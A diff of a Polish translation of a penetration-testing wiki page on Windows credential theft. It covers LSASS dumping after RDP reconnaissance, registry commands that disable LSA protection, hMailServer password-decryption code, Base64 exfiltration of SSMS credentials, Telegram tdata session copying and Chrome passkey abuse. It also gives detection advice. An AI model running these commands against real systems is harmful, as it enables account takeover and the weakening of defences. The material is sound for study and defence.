-Obiekty NTDS można wyodrębnić do bazy danych SQLite za pomocą [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite). Wyodrębniane są nie tylko sekrety, ale także całe obiekty wraz z ich atrybutami, co umożliwia dalsze pozyskiwanie informacji, gdy surowy plik NTDS.dit został już pobrany.
+Obiekty NTDS można wyodrębnić do bazy danych SQLite za pomocą [ntdsdotsqlite](https://github.com/almandin/ntdsdotsqlite). Wyodrębniane są nie tylko sekrety, ale również całe obiekty wraz z ich atrybutami, co pozwala na dalsze pozyskiwanie informacji z wcześniej pobranego surowego pliku NTDS.dit.
 
 ```
 ntdsdotsqlite ntds.dit -o ntds.sqlite --system SYSTEM.hive
 ```
 
-Hive `SYSTEM` jest opcjonalny, ale umożliwia odszyfrowanie sekretów (hashy NT i LM, dodatkowych poświadczeń, takich jak hasła w postaci jawnego tekstu, klucze Kerberos lub trust, historia haseł NT i LM). Oprócz innych informacji wyodrębniane są następujące dane: konta użytkowników i komputerów wraz z ich hashami, flagi UAC, znaczniki czasu ostatniego logowania i zmiany hasła, opisy kont, nazwy, UPN, SPN, grupy i członkostwo rekurencyjne, drzewo jednostek organizacyjnych i członkostwo, zaufane domeny wraz z typem, kierunkiem i atrybutami trustów...
+Gałąź `SYSTEM` jest opcjonalna, ale umożliwia odszyfrowanie sekretów (hashy NT i LM oraz dodatkowych poświadczeń, takich jak hasła w postaci jawnego tekstu, klucze Kerberos lub klucze zaufania, a także historia haseł NT i LM). Oprócz innych informacji wyodrębniane są następujące dane: konta użytkowników i komputerów wraz z ich hashami, flagi UAC, znaczniki czasu ostatniego logowania i zmiany hasła, opisy kont, nazwy, UPN, SPN, grupy i członkostwo rekurencyjne, struktura jednostek organizacyjnych i członkostwo w nich, zaufane domeny wraz z typem, kierunkiem i atrybutami relacji zaufania...
 
 ## Lazagne
 
-Pobierz plik binarny [stąd](https://github.com/AlessandroZ/LaZagne/releases). Możesz użyć tego pliku binarnego do wyodrębniania poświadczeń z różnych programów.
+Pobierz plik binarny [tutaj](https://github.com/AlessandroZ/LaZagne/releases). Możesz użyć go do wyodrębniania poświadczeń z różnych programów.
 
 ```
 lazagne.exe all
 ```
 
-## Inne narzędzia do wyodrębniania poświadczeń z SAM i LSASS
+## <span class="translation-source-anchor" id="other-tools-for-extracting-credentials-from-sam-and-lsass"></span>Inne narzędzia do wyodrębniania poświadczeń z SAM i LSASS
 
-### Windows credentials Editor (WCE)
+### Windows Credentials Editor (WCE)
 
-To narzędzie może służyć do wyodrębniania poświadczeń z pamięci. Pobierz je ze strony: [http://www.ampliasecurity.com/research/windows-credentials-editor/](https://www.ampliasecurity.com/research/windows-credentials-editor/)
+To narzędzie umożliwia wyodrębnianie poświadczeń z pamięci. Pobierz je ze strony: [http://www.ampliasecurity.com/research/windows-credentials-editor/](https://www.ampliasecurity.com/research/windows-credentials-editor/)
 
 ### fgdump
 
@@ -355,15 +355,15 @@ type outpwdump
 
 ### PwDump7
 
-Pobierz go z:[ http://www.tarasco.org/security/pwdump_7](http://www.tarasco.org/security/pwdump_7) i po prostu **uruchom**, a hasła zostaną wyodrębnione.
+Pobierz je ze strony:[ http://www.tarasco.org/security/pwdump_7](http://www.tarasco.org/security/pwdump_7) i po prostu **uruchom** , a hasła zostaną wyodrębnione.
 
-## Zbieranie danych z bezczynnych sesji RDP i osłabianie zabezpieczeń
+## <span class="translation-source-anchor" id="mining-idle-rdp-sessions-and-weakening-security-controls"></span>Wydobywanie informacji z bezczynnych sesji RDP i osłabianie zabezpieczeń
 
-RAT FinalDraft grupy Ink Dragon zawiera tasker `DumpRDPHistory`, którego techniki przydadzą się każdemu red-teamerowi:<sup>[[3]](#references)</sup>
+RAT FinalDraft grupy Ink Dragon zawiera moduł `DumpRDPHistory`, którego techniki przydadzą się każdemu red teamerowi:<sup>[[3]](#references)</sup>
 
-### Zbieranie telemetrii w stylu DumpRDPHistory
+### <span class="translation-source-anchor" id="dumprdphistory-style-telemetry-collection"></span>Zbieranie danych telemetrycznych w stylu DumpRDPHistory
 
-* **Docelowe serwery RDP** – przeanalizuj każdy hive użytkownika pod adresem `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*`. Każdy podklucz przechowuje nazwę serwera, `UsernameHint` i znacznik czasu ostatniej modyfikacji. Możesz odtworzyć logikę FinalDraft za pomocą PowerShella:
+* **Docelowe hosty wychodzących połączeń RDP** – przeanalizuj wszystkie profile użytkowników w `HKU\<SID>\SOFTWARE\Microsoft\Terminal Server Client\Servers\*`. Każdy podklucz zawiera nazwę serwera, `UsernameHint` i znacznik czasu ostatniej modyfikacji. Możesz odtworzyć logikę FinalDraft za pomocą PowerShell:
 
   ```powershell
   Get-ChildItem HKU:\ | Where-Object { $_.Name -match "S-1-5-21" } | ForEach-Object {
@@ -376,7 +376,7 @@ RAT FinalDraft grupy Ink Dragon zawiera tasker `DumpRDPHistory`, którego techni
   }
   ```
 
-* **Ślady przychodzących połączeń RDP** – przeszukaj dziennik `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` pod kątem identyfikatorów zdarzeń **21** (pomyślne logowanie) i **25** (rozłączenie), aby ustalić, kto administrował maszyną:
+* **Ślady przychodzących połączeń RDP** – przeszukaj dziennik `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational` pod kątem identyfikatorów zdarzeń **21** (pomyślne logowanie) i **25** (rozłączenie), aby ustalić, kto administrował tym komputerem:
 
   ```powershell
   Get-WinEvent -LogName "Microsoft-Windows-TerminalServices-LocalSessionManager/Operational" \
@@ -384,11 +384,11 @@ RAT FinalDraft grupy Ink Dragon zawiera tasker `DumpRDPHistory`, którego techni
     | Select-Object TimeCreated,@{n='User';e={$_.Properties[1].Value}},@{n='IP';e={$_.Properties[2].Value}}
   ```
 
-Gdy już wiesz, który Domain Admin regularnie się łączy, zrób dump LSASS (za pomocą LalsDumper/Mimikatz), gdy jego **rozłączona** sesja nadal istnieje. Fallback CredSSP + NTLM pozostawia jego verifier i tokeny w LSASS, które można następnie odtworzyć przez SMB/WinRM, aby przejąć `NTDS.dit` lub wdrożyć persistence na kontrolerach domeny.
+Gdy już wiesz, który administrator domeny regularnie się łączy, zrzut pamięci procesu LSASS (za pomocą LalsDumper/Mimikatz) wykonaj, gdy jego **rozłączona** sesja nadal istnieje. Mechanizmy CredSSP i awaryjne użycie NTLM pozostawiają w LSASS dane weryfikacyjne i tokeny, które można następnie odtworzyć przez SMB/WinRM, aby pozyskać `NTDS.dit` lub utrwalić dostęp na kontrolerach domeny.
 
-### Obniżanie poziomu zabezpieczeń rejestru przez FinalDraft
+### <span class="translation-source-anchor" id="registry-downgrades-targeted-by-finaldraft"></span>Zmiany rejestru wprowadzane przez FinalDraft w celu obniżenia zabezpieczeń
 
-Ten sam implant manipuluje również kilkoma kluczami rejestru, aby ułatwić kradzież poświadczeń:<sup>[[3]](#references)</sup>
+Ten sam implant modyfikuje także kilka kluczy rejestru, aby ułatwić kradzież poświadczeń:<sup>[[3]](#references)</sup>
 
 ```cmd
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 1 /f
@@ -397,18 +397,18 @@ reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v DSRMAdminLogonBehavior /t R
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f
 ```
 
-* `DisableRestrictedAdmin=1` wyłącza Restricted Admin dla przychodzącego RDP; **nie** umożliwia pass-the-hash w tym trybie. Ustawienie wartości `0` zezwala na Restricted Admin na komputerze docelowym, ale klient musi zażądać `/RestrictedAdmin` albo użyć zasad wymagających Restricted Admin.<sup>[[14]](#references)</sup> Sam hash nie daje zdalnych uprawnień administratora; zobacz [wymagania wstępne uwierzytelniania RDP](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
+* `DisableRestrictedAdmin=1` wyłącza tryb Restricted Admin dla przychodzących połączeń RDP; **nie** umożliwia przechodzenia z użyciem skrótu za pośrednictwem tego trybu. Ustawienie wartości na `0` umożliwia tryb Restricted Admin na komputerze docelowym, ale klient musi zażądać `/RestrictedAdmin` lub użyć zasad wymagających trybu Restricted Admin.<sup>[[14]](#references)</sup> Sam skrót nie nadaje zdalnych uprawnień administratora; zobacz [wymagania wstępne dotyczące uwierzytelniania RDP](../../network-services-pentesting/pentesting-rdp.md).<sup>[[15]](#references)</sup>
 * `LocalAccountTokenFilterPolicy=1` wyłącza filtrowanie tokenów UAC, dzięki czemu lokalni administratorzy otrzymują nieograniczone tokeny przez sieć.
-* `DSRMAdminLogonBehavior=2` pozwala administratorowi DSRM logować się, gdy DC jest online, dając atakującym dostęp do kolejnego wbudowanego konta o wysokich uprawnieniach.
-* `RunAsPPL=0` usuwa zabezpieczenia LSASS PPL, dzięki czemu narzędzia do zrzucania pamięci, takie jak LalsDumper, mogą uzyskać do niej łatwy dostęp.
+* `DSRMAdminLogonBehavior=2` umożliwia administratorowi DSRM logowanie się, gdy kontroler domeny jest online, dając atakującym dostęp do kolejnego wbudowanego konta o wysokich uprawnieniach.
+* `RunAsPPL=0` usuwa zabezpieczenia PPL procesu LSASS, ułatwiając zrzutującym, takim jak LalsDumper, odczyt pamięci.
 
-## Dane uwierzytelniające konfiguracji hMailServer (po przejęciu)
+## <span class="translation-source-anchor" id="hmailserver-configuration-credentials-post-compromise"></span>Poświadczenia konfiguracyjne hMailServer (po przejęciu systemu)
 
-Sprawdź dokładne pliki konfiguracyjne `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` oraz `C:\ProgramData\hMailServer\hMailServer.ini`, zależnie od układu instalacji. Czytelna, niepusta wartość `[Security] AdministratorPassword=` jest hashem hasła administratora hMailServer; nie stanowi dowodu na znajomość hasła administratora Windows. Jeśli te dane uwierzytelniające zostaną odzyskane, przejście na konto Windows wymaga niezależnego potwierdzenia ponownego użycia hasła oraz uprawnień do logowania.
+Sprawdź dokładne pliki konfiguracyjne `C:\Program Files\hMailServer\Bin\hMailServer.ini`, `C:\Program Files (x86)\hMailServer\Bin\hMailServer.ini` i `C:\ProgramData\hMailServer\hMailServer.ini` odpowiednio do układu instalacji. Czytelna, niepusta wartość `[Security] AdministratorPassword=` to skrót hasła administratora hMailServer; nie świadczy ona o haśle administratora systemu Windows. Jeśli dane uwierzytelniające zostaną odzyskane, przejęcie konta Windows wymaga niezależnego potwierdzenia ponownego użycia hasła oraz uprawnień do logowania.
 
-W instalacjach korzystających z bazy SQL CE osobna wartość `[Database] Password=` w pliku INI chroni bazę danych. W starszych instalacjach ta wartość jest szyfrowana algorytmem Blowfish przy użyciu statycznego klucza `THIS_KEY_IS_NOT_SECRET` i zamiany kolejności bajtów w 4-bajtowych słowach. Użyj ciągu szesnastkowego z pliku INI w tym fragmencie kodu Python:<sup>[[2]](#references)</sup>
+W przypadku instalacji korzystających z bazy danych SQL CE osobna wartość `[Database] Password=` w pliku INI chroni bazę danych. W starszych instalacjach ta wartość jest szyfrowana algorytmem Blowfish przy użyciu statycznego klucza `THIS_KEY_IS_NOT_SECRET` i zamiany kolejności bajtów w 4-bajtowych słowach. Użyj ciągu szesnastkowego z pliku INI w tym fragmencie kodu Python:<sup>[[2]](#references)</sup>
 
-Najpierw potwierdź, że bieżące konto może odczytać **zarówno** plik INI, jak i odpowiadającą mu bazę danych SQL CE `.sdf`. Hasło z pliku INI chroni bazę danych; jest oddzielne od hashy haseł kont skrzynek pocztowych przechowywanych w bazie. Oglądaj lub aktualizuj **kopię** używanej bazy danych — nigdy aktywny plik.
+Najpierw upewnij się, że bieżące konto może odczytać **zarówno** plik INI, jak i odpowiadającą mu bazę danych SQL CE `.sdf`. Hasło z pliku INI chroni bazę danych; jest odrębne od skrótów haseł kont pocztowych przechowywanych w tej bazie. Badaj lub aktualizuj **kopię** używanej bazy danych — nigdy aktywny plik.
 
 ```python
 from Crypto.Cipher import Blowfish
@@ -423,7 +423,7 @@ plain = swap4(Blowfish.new(key, Blowfish.MODE_ECB).decrypt(swap4(enc))).rstrip(b
 print(plain.decode())
 ```
 
-Mając hasło w postaci jawnego tekstu, skopiuj bazę danych SQL CE, aby uniknąć blokad pliku, załaduj 32-bitowy provider i w razie potrzeby przeprowadź aktualizację przed wyszukiwaniem hashy:
+Mając hasło w postaci jawnej, skopiuj bazę SQL CE, aby uniknąć blokady pliku, załaduj dostawcę 32-bitowego i w razie potrzeby zaktualizuj bazę przed wyszukiwaniem skrótów:
 
 ```powershell
 Copy-Item "C:\Program Files (x86)\hMailServer\Database\hMailServer.sdf" C:\Windows\Temp\
@@ -434,44 +434,44 @@ $conn = New-Object System.Data.SqlServerCe.SqlCeConnection("Data Source=C:\Windo
 $cmd = $conn.CreateCommand(); $cmd.CommandText = "SELECT accountaddress,accountpassword FROM hm_accounts"; $cmd.ExecuteReader()
 ```
 
-Kolumna `accountpassword` używa formatu hashy hMailServer (tryb hashcat `1421`). Złamane hasło skrzynki pocztowej pozwala na pivot do konta Windows tylko wtedy, gdy to hasło jest ponownie używane przez konto lokalne/domenowe i konto to ma wymagane uprawnienia do zdalnego logowania.
+Kolumna `accountpassword` używa formatu skrótów hMailServer (tryb hashcat `1421`). Złamane hasło do skrzynki pocztowej umożliwia przejęcie konta Windows tylko wtedy, gdy to samo hasło jest używane przez konto lokalne lub domenowe, a konto to ma wymagane uprawnienia do zdalnego logowania.
 
-## Przechwytywanie callbacku logowania LSA (LsaApLogonUserEx2)
+## <span class="translation-source-anchor" id="lsa-logon-callback-interception-lsaaplogonuserex2"></span>Przechwytywanie wywołań zwrotnych logowania LSA (LsaApLogonUserEx2)
 
-Niektóre narzędzia przechwytują **hasła logowania w postaci jawnej** przez przechwytywanie callbacku logowania LSA `LsaApLogonUserEx2`. Chodzi o to, by podpiąć hook lub opakować callback pakietu uwierzytelniania, dzięki czemu poświadczenia są przechwytywane **podczas logowania** (przed hashowaniem), a następnie zapisywane na dysku lub zwracane operatorowi. Zwykle implementuje się to jako helper, który wstrzykuje się do LSA lub rejestruje w nim, a następnie zapisuje każde udane logowanie interaktywne/sieciowe wraz z nazwą użytkownika, domeną i hasłem.<sup>[[1]](#references)</sup>
+Niektóre narzędzia przechwytują **hasła logowania w postaci jawnej** , przechwytując wywołanie zwrotne logowania LSA `LsaApLogonUserEx2`. Pomysł polega na podpięciu lub opakowaniu wywołania zwrotnego pakietu uwierzytelniania, aby przechwycić dane uwierzytelniające **podczas logowania** (przed haszowaniem), a następnie zapisać je na dysku lub przekazać operatorowi. Zwykle realizuje się to za pomocą pomocniczego programu, który wstrzykuje się do LSA lub rejestruje w nim, a następnie zapisuje każde udane logowanie interaktywne lub sieciowe wraz z nazwą użytkownika, domeną i hasłem.<sup>[[1]](#references)</sup>
 
 Uwagi operacyjne:
-- Do załadowania helpera w ścieżce uwierzytelniania wymagane są uprawnienia lokalnego administratora/SYSTEM.
-- Przechwycone poświadczenia pojawiają się tylko wtedy, gdy nastąpi logowanie (interaktywne, RDP, usługi lub sieciowe — zależnie od hooka).
+- Załadowanie programu pomocniczego do ścieżki uwierzytelniania wymaga lokalnych uprawnień administratora lub SYSTEM.
+- Przechwycone dane uwierzytelniające pojawiają się tylko podczas logowania (interaktywnego, przez RDP, usługi lub sieć — zależnie od użytego mechanizmu przechwytywania).
 
-## Zapisane poświadczenia połączeń SSMS (sqlstudio.bin)
+## <span class="translation-source-anchor" id="ssms-saved-connection-credentials-sqlstudiobin"></span>Zapisane dane logowania SSMS (sqlstudio.bin)
 
-SQL Server Management Studio (SSMS) przechowuje zapisane informacje o połączeniach w pliku `sqlstudio.bin` przypisanym do użytkownika. Dedykowane narzędzia do zrzutu danych mogą przeanalizować ten plik i odzyskać zapisane poświadczenia SQL. W powłokach, które zwracają wyłącznie wynik polecenia, plik jest często eksfiltrowany przez zakodowanie go w Base64 i wypisanie na stdout.<sup>[[1]](#references)</sup>
+SQL Server Management Studio (SSMS) przechowuje zapisane informacje o połączeniach w pliku `sqlstudio.bin` przypisanym do użytkownika. Specjalne narzędzia do zrzutu danych mogą analizować ten plik i odzyskiwać zapisane dane uwierzytelniające SQL. W powłokach, które zwracają tylko wynik polecenia, plik jest często wykradany przez zakodowanie go w Base64 i wypisanie na standardowe wyjście.<sup>[[1]](#references)</sup>
 
 ```cmd
 certutil -encode sqlstudio.bin sqlstudio.b64
 type sqlstudio.b64
 ```
 
-Po stronie operatora odbuduj plik i uruchom lokalnie dumper, aby odzyskać poświadczenia:
+Po stronie operatora odtwórz plik i lokalnie uruchom narzędzie do zrzutu danych, aby odzyskać dane uwierzytelniające:
 
 ```bash
 base64 -d sqlstudio.b64 > sqlstudio.bin
 ```
 
-## Kradzież sesji przeglądarki i plików cookie za pomocą Chrome DevTools Protocol
+## <span class="translation-source-anchor" id="browser-session-and-cookie-theft-via-chrome-devtools-protocol"></span>Kradzież sesji przeglądarki i plików cookie za pośrednictwem protokołu Chrome DevTools
 
 {{#ref}}
 ../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md#enabling-cdp-inside-a-live-chromium-process
 {{#endref}}
 
-## Kradzież sesji Telegram Desktop `tdata`
+## <span class="translation-source-anchor" id="telegram-desktop-tdata-session-theft"></span>Kradzież sesji Telegram Desktop z katalogu `tdata`
 
-Telegram Desktop przechowuje dane autoryzacji i stan konta w katalogu **`tdata`**. Skopiowaną sesję można załadować za pomocą zgodnych narzędzi, aby uwierzytelnić się bez hasła do konta, dopóki autoryzacja pozostaje ważna; jeśli włączono szyfrowanie danych lokalnych, stealer potrzebuje również kodu dostępu. Uwierzytelniona sesja może następnie ujawnić dane tożsamości, metadane dialogów i członkostwa, wiadomości oraz możliwe do pobrania multimedia.<sup>[[10]](#references)</sup>
+Telegram Desktop przechowuje informacje o autoryzacji i stanie konta w swoim katalogu **`tdata`** . Skopiowaną sesję można załadować za pomocą zgodnego narzędzia, aby uwierzytelnić się bez hasła do konta, dopóki autoryzacja pozostaje ważna; jeśli włączono szyfrowanie danych lokalnych, złodziej musi również znać kod dostępu. Uwierzytelniona sesja może następnie ujawnić dane identyfikacyjne, metadane dialogów i członkostwa, wiadomości oraz pliki multimedialne do pobrania.<sup>[[10]](#references)</sup>
 
-### Wykrywanie i pozyskiwanie
+### <span class="translation-source-anchor" id="discovery-and-acquisition"></span>Wykrywanie i pozyskiwanie
 
-Przeszukaj zarówno zainstalowane, jak i przenośne lokalizacje; nazwy pakietów Microsoft Store mogą się różnić, dlatego wylicz katalogi pakietów zawierające `TelegramMessenge` i sprawdź ich poddrzewo `LocalCache\Roaming`.<sup>[[10]](#references)</sup>
+Przeszukuj zarówno układy instalacyjne, jak i przenośne; nazwy pakietów Microsoft Store są różne, więc wylicz katalogi pakietów zawierające `TelegramMessenge` i sprawdź ich podkatalog `LocalCache\Roaming`.<sup>[[10]](#references)</sup>
 
 ```powershell
 # Standard Telegram Desktop installation
@@ -486,36 +486,36 @@ Get-ChildItem "$env:LOCALAPPDATA\Packages" -Directory |
 Get-ChildItem C:\ -Recurse -Directory -Filter tdata -ErrorAction SilentlyContinue
 ```
 
-Jeśli zwykłe odczyty się nie powiodą, a token procesu **już zawiera i ma włączone** `SeBackupPrivilege`, dostęp uwzględniający tryb kopii zapasowej stanowi rozwiązanie awaryjne; nie uzyskuje tego uprawnienia ani nie podnosi poziomu uprawnień procesu. `CreateFileW` z `FILE_FLAG_BACKUP_SEMANTICS` może zażądać semantyki kopii zapasowej/przywracania i ominąć kontrole zabezpieczeń plików, jeśli token zawiera wymagane uprawnienia, ale sama flaga nie omija niezgodnej blokady współdzielenia.<sup>[[10]](#references)[[11]](#references)</sup>
+Jeśli zwykły odczyt się nie powiedzie, a token procesu **już zawiera i ma włączone** `SeBackupPrivilege`, dostęp uwzględniający kopie zapasowe stanowi rozwiązanie awaryjne; nie uzyskuje on tego uprawnienia ani nie podnosi uprawnień procesu. `CreateFileW` z `FILE_FLAG_BACKUP_SEMANTICS` może zażądać semantyki tworzenia/przywracania kopii zapasowych i ominąć kontrole zabezpieczeń plików, jeśli token ma wymagane uprawnienia, ale sama flaga nie przełamuje niezgodnej blokady współdzielenia.<sup>[[10]](#references)[[11]](#references)</sup>
 
-W przypadku aktywnych zablokowanych plików utwórz/odczytaj **Volume Shadow Copy**; w przypadku plików zablokowanych przez ACL `robocopy /B` używa trybu kopii zapasowej i omija ACL plików oraz katalogów.<sup>[[10]](#references)[[12]](#references)</sup>
+W przypadku aktywnych, zablokowanych plików utwórz/odczytaj kopię **Volume Shadow Copy**; w przypadku plików blokowanych przez ACL użyj `robocopy /B`, które działa w trybie kopii zapasowej i omija listy ACL plików oraz katalogów.<sup>[[10]](#references)[[12]](#references)</sup>
 
 ```cmd
 whoami /priv
 robocopy "%APPDATA%\Telegram Desktop\tdata" "C:\Temp\tdata" /E /B
 ```
 
-Implant, który oszczędza przepustowość, może najpierw przesłać tylko spis ścieżek plików, otrzymać identyfikator migawki oraz ścieżki już przechowywane przez C2, a następnie przesłać tylko brakujące pliki. Dlatego niewielkie transfery przyrostowe po rekurencyjnym enumerowaniu `tdata` nadal mogą oznaczać udaną kradzież sesji.<sup>[[10]](#references)</sup>
+Implant oszczędzający przepustowość może najpierw przesłać wyłącznie spis ścieżek plików, otrzymać identyfikator migawki oraz ścieżki już przechowywane przez C2 i przesłać tylko brakujące pliki. Dlatego niewielkie, przyrostowe transfery po rekurencyjnym wyliczeniu zawartości `tdata` nadal mogą oznaczać skuteczną kradzież sesji.<sup>[[10]](#references)</sup>
 
-### Wykrywanie i przeciwdziałanie
+### <span class="translation-source-anchor" id="detection-and-containment"></span>Wykrywanie i reagowanie
 
-Skoreluj rekurencyjny dostęp do `tdata` przez proces inny niż Telegram z włączeniem `SeBackupPrivilege`, otwieraniem plików z semantyką kopii zapasowej, aktywnością VSS lub procesem potomnym `robocopy.exe` używającym `/B`. Szukaj też szybkiego enumerowania zarówno `%APPDATA%`, jak i `%LOCALAPPDATA%\Packages`, po którym następują połączenia wychodzące z tego samego procesu. Po przejęciu konta użyj **Ustawienia → Urządzenia** (lub **Prywatność i bezpieczeństwo → Aktywne sesje**), aby zakończyć nierozpoznane sesje; samo włączenie weryfikacji dwuetapowej nie unieważnia wcześniej skradzionej autoryzacji.<sup>[[10]](#references)[[13]](#references)</sup>
+Koreluj rekurencyjny dostęp do `tdata` przez proces inny niż Telegram z włączeniem `SeBackupPrivilege`, otwieraniem plików z semantyką kopii zapasowej, aktywnością VSS lub procesem potomnym `robocopy.exe` używającym `/B`. Szukaj też szybkiego wyliczania zawartości zarówno `%APPDATA%`, jak i `%LOCALAPPDATA%\Packages`, po którym następują połączenia wychodzące z tego samego procesu. Po naruszeniu bezpieczeństwa użyj **Ustawienia → Urządzenia** (lub **Prywatność i bezpieczeństwo → Aktywne sesje**), aby zakończyć nierozpoznane sesje; samo włączenie weryfikacji dwuetapowej nie unieważnia wcześniej skradzionej autoryzacji.<sup>[[10]](#references)[[13]](#references)</sup>
 
-## Kradzież danych uwierzytelniających passkeys / WebAuthn z Chrome w systemie Windows
+## <span class="translation-source-anchor" id="passkeys--webauthn-credential-theft-from-chrome-on-windows"></span>Kradzież kluczy dostępu / poświadczeń WebAuthn z Chrome w systemie Windows
 
-Jeśli uzyskano możliwość wykonywania kodu jako **użytkownik będący ofiarą** na hoście z systemem Windows i używającym **Chrome + zsynchronizowanych passkeys w Google Password Manager**, passkeys stają się interesującym celem post-exploitation nawet **bez uprawnień administratora/SYSTEM**.<sup>[[4]](#references)</sup>
+Jeśli uzyskano możliwość wykonywania kodu jako **użytkownik będący ofiarą** na hoście Windows korzystającym z **Chrome i kluczy dostępu synchronizowanych przez Menedżera haseł Google**, klucze dostępu stają się interesującym celem po eksploatacji, nawet **bez uprawnień administratora/SYSTEM**.<sup>[[4]](#references)</sup>
 
-### Interesujące artefakty lokalne
+### <span class="translation-source-anchor" id="interesting-local-artifacts"></span>Interesujące artefakty lokalne
 
 ```text
 %LocalAppData%\Google\Chrome\User Data\<Profile>\Sync Data\LevelDB
 %LocalAppData%\Google\Chrome\User Data\<Profile>\passkey_enclave_state
 ```
 
-- **`Sync Data\LevelDB`** przechowuje zakodowane w protobuf rekordy **`WebauthnCredentialSpecifics`**. Proces działający jako ten sam użytkownik może wyliczyć **RP ID**, **nazwę użytkownika**, **credential ID** oraz zaszyfrowane materiały klucza prywatnego synchronizowanych passkeys.<sup>[[5]](#references)</sup>
-- **`passkey_enclave_state`** przechowuje lokalny stan rejestracji urządzenia, taki jak **`wrapped_identity_private_key`** oraz opakowany sekret używany do odzyskiwania synchronizowanych poświadczeń.<sup>[[4]](#references)</sup>
+- **`Sync Data\LevelDB`** przechowuje zakodowane w protobuf rekordy **`WebauthnCredentialSpecifics`** . Proces działający jako ten sam użytkownik może wyliczyć **identyfikator RP**, **nazwę użytkownika**, **identyfikator poświadczenia** oraz zaszyfrowane dane klucza prywatnego synchronizowanych kluczy dostępu.<sup>[[5]](#references)</sup>
+- **`passkey_enclave_state`** przechowuje stan rejestracji lokalnego urządzenia, taki jak **`wrapped_identity_private_key`** , oraz opakowany sekret używany do odzyskiwania synchronizowanych poświadczeń.<sup>[[4]](#references)</sup>
 
-Szybka analiza:
+Szybka wstępna analiza:
 
 ```powershell
 Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -Force |
@@ -523,9 +523,9 @@ Get-ChildItem "$env:LOCALAPPDATA\Google\Chrome\User Data" -Recurse -Force |
   Select-Object FullName, Length, LastWriteTime
 ```
 
-### Obiekty blob klucza powiązanego z TPM nadal można wykorzystać jako lokalną wyrocznię podpisującą
+### <span class="translation-source-anchor" id="tpm-bound-key-blobs-can-still-be-abused-as-a-local-signing-oracle"></span>Obiekty blob kluczy powiązanych z TPM nadal mogą być nadużywane jako lokalna usługa podpisywania
 
-Jeśli przeglądarka eksportuje klucz tożsamości obsługiwany przez TPM jako **`NCRYPT_OPAQUE_KEY_BLOB`** i zapisuje ten blob w stanie dostępnym dla użytkownika, malware **nie** musi wyodrębniać surowego klucza prywatnego. Może po prostu ponownie zaimportować blob na **tym samym komputerze** i poprosić lokalny TPM o podpisanie danych kontrolowanych przez atakującego:<sup>[[4]](#references)[[6]](#references)</sup>
+Jeśli przeglądarka eksportuje klucz tożsamości obsługiwany przez TPM jako **`NCRYPT_OPAQUE_KEY_BLOB`** i zapisuje ten obiekt blob w stanie dostępnym dla użytkownika, złośliwe oprogramowanie **nie** musi wyodrębniać surowego klucza prywatnego. Może po prostu ponownie zaimportować obiekt blob na **tym samym komputerze** i poprosić lokalny TPM o podpisanie danych kontrolowanych przez atakującego:<sup>[[4]](#references)[[6]](#references)</sup>
 
 ```c
 NCryptOpenStorageProvider(...)
@@ -533,51 +533,51 @@ NCryptImportKey(..., NCRYPT_OPAQUE_KEY_BLOB, ...)
 NCryptSignHash(...)
 ```
 
-Oznacza to, że **powiązanie ze sprzętem uniemożliwia eksport poza urządzenie, ale nie użycie przez tego samego użytkownika na przejętym punkcie końcowym**.
+Oznacza to, że **powiązanie sprzętowe uniemożliwia eksport poza urządzenie, ale nie użycie przez tego samego użytkownika na przejętym punkcie końcowym**.
 
-### Praktyczne ścieżki nadużyć
+### <span class="translation-source-anchor" id="practical-abuse-paths"></span>Praktyczne ścieżki nadużyć
 
-1. **Pass-ta-key / relay tożsamości urządzenia**<sup>[[4]](#references)</sup>
-   - Wylicz `WebauthnCredentialSpecifics` z LevelDB przeglądarki Chrome.
-   - Rozpocznij logowanie za pomocą passkey i uzyskaj nowy challenge WebAuthn.
-   - Użyj skradzionego bloba `wrapped_identity_private_key` na TPM ofiary, aby podpisać powiązanie żądania cloud-authenticator.
-   - Przekaż zwrócone assertion do strony ufającej.
-   - Jest to szczególnie przydatne, gdy RP akceptuje `userVerification=preferred` lub nie odrzuca assertion z **`UV=0`**.
+1. **Przekazywanie klucza dostępu / tożsamości urządzenia**<sup>[[4]](#references)</sup>
+   - Wylicz `WebauthnCredentialSpecifics` z bazy LevelDB Chrome'a.
+   - Rozpocznij logowanie za pomocą klucza dostępu i uzyskaj nową wartość challenge WebAuthn.
+   - Użyj skradzionego bloku `wrapped_identity_private_key` na module TPM ofiary, aby podpisać powiązanie żądania uwierzytelniacza w chmurze.
+   - Przekaż zwrócone potwierdzenie stronie ufającej.
+   - Jest to szczególnie cenne, gdy RP akceptuje `userVerification=preferred` lub nie odrzuca potwierdzeń z **`UV=0`**.
 2. **Przejęcie oczekującego klucza UV**<sup>[[4]](#references)</sup>
-   - Wymuś ponowne onboardowanie, usuwając `passkey_enclave_state` lub wysyłając prawidłową, podpisaną operację `device/forget`.
-   - Jeśli po onboardowaniu urządzenie pozostaje w stanie **`uv_key_pending`**, zarejestruj kontrolowany przez atakującego publiczny klucz UV.
-   - Jeśli dostawca nie weryfikuje atestacji / pochodzenia z bezpiecznego sprzętu dla nowego klucza UV, późniejsze podpisy z klucza atakującego są traktowane jako **`UV=1`**.
-3. **Kradzież master secret / odzyskiwanie SDS**<sup>[[4]](#references)</sup>
-   - Wymuś odzyskiwanie lub ponowne dołączenie, aby Chrome pobrał master secret zsynchronizowanych passkey.
-   - Obserwuj ponowne utworzenie/modyfikację `passkey_enclave_state`, a następnie zrzutuj pamięć Chrome, gdy tekst jawny **security domain secret (SDS)** znajduje się w pamięci.
-   - Użyj odzyskanego SDS do odszyfrowania zaszyfrowanych pól w każdym rekordzie `WebauthnCredentialSpecifics` i odzyskania przenośnych kluczy prywatnych WebAuthn.
+   - Wymuś ponowną rejestrację, usuwając `passkey_enclave_state` lub wysyłając prawidłowo podpisaną operację `device/forget`.
